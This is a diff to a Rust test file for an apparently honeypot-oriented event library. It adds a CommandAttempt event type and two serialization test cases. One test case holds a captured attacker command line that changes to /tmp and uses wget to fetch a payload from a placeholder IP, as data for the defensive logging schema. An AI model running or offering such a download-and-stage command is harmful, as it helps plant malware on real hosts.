@@ -17,11 +17,11 @@ use std::path::{Path, PathBuf};
 
 use chimera_event::timestamp::parse_rfc3339;
 use chimera_event::{
-    AuthAttempt, CapturedText, EndReason, Endpoint, Environment, Event, EventBody, HttpBody,
-    HttpHeader, HttpRequest, HttpSummary, KINDS, ParseError, PasswordCapture, PasswordMode,
-    RawCapture, RejectReason, SensorHealth, SensorInfo, SessionEnd, SessionRejected, SessionStart,
-    Signature, SignatureAlg, TelnetCommand, TelnetFingerprint, TelnetOption, Transport,
-    json_schema,
+    AuthAttempt, CapturedText, CommandAttempt, CommandContext, EndReason, Endpoint, Environment,
+    Event, EventBody, HttpBody, HttpHeader, HttpRequest, HttpSummary, KINDS, ParseError,
+    PasswordCapture, PasswordMode, RawCapture, RejectReason, SensorHealth, SensorInfo, SessionEnd,
+    SessionRejected, SessionStart, Signature, SignatureAlg, TelnetCommand, TelnetFingerprint,
+    TelnetOption, Transport, json_schema,
 };
 use serde_json::Value;
 use uuid::Uuid;
@@ -227,6 +227,23 @@ fn cases() -> Vec<(&'static str, Event)> {
     bodies.push(EventBody::SensorHealth(SensorHealth {
         events_dropped_oversized_unreported: std::num::NonZeroU32::new(1),
         ..SensorHealth::default()
+    }));
+    // #103 (agreed, field rev 1): command attempts with and without URLs and flags.
+    bodies.push(EventBody::CommandAttempt(CommandAttempt {
+        command: std::num::NonZeroU32::MIN,
+        context: CommandContext::TelnetLogin,
+        line: "enable".into(),
+        truncated: false,
+        urls: None,
+        urls_truncated: false,
+    }));
+    bodies.push(EventBody::CommandAttempt(CommandAttempt {
+        command: std::num::NonZeroU32::MAX,
+        context: CommandContext::TelnetLogin,
+        line: "cd /tmp; wget http://192.0.2.44/a; tftp \u{1b}x".into(),
+        truncated: true,
+        urls: Some(vec!["http://192.0.2.44/a".into()]),
+        urls_truncated: true,
     }));
 
     let ts = parse_rfc3339("2026-11-28T18:45:26.014Z").unwrap();
